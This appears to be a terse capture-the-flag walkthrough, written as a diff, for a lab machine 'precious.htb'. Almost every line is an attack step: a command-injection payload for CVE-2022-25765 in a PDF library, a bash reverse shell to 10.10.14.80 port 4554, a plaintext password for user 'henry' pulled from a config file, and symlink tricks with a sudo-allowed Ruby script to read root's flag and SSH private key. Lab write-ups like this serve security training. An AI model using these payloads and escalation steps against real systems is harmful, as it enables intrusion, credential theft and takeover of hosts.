@@ -1,0 +1,12 @@
+→ precious.htb
+burp, request: PDF 0.8.6, CVE-2022-25765
+command: http://example.com/?name=#{'%20`command`'}
+rev-shell: http://example.com/?name=#{'%20`bash -c "bash -i >& /dev/tcp/10.10.14.80/4554 0>&1"`'}
+
+ruby$ cat .bundle/config
+henry:Q3c1AqGHtoI0aXAYFH
+
+henry$ ln -s /root/root.txt dependencies.yml
+henry$ ln -s /root/.ssh/id_rsa dependencies.yml
+henry$ sudo /usr/bin/ruby /opt/update_dependencies.rb
+
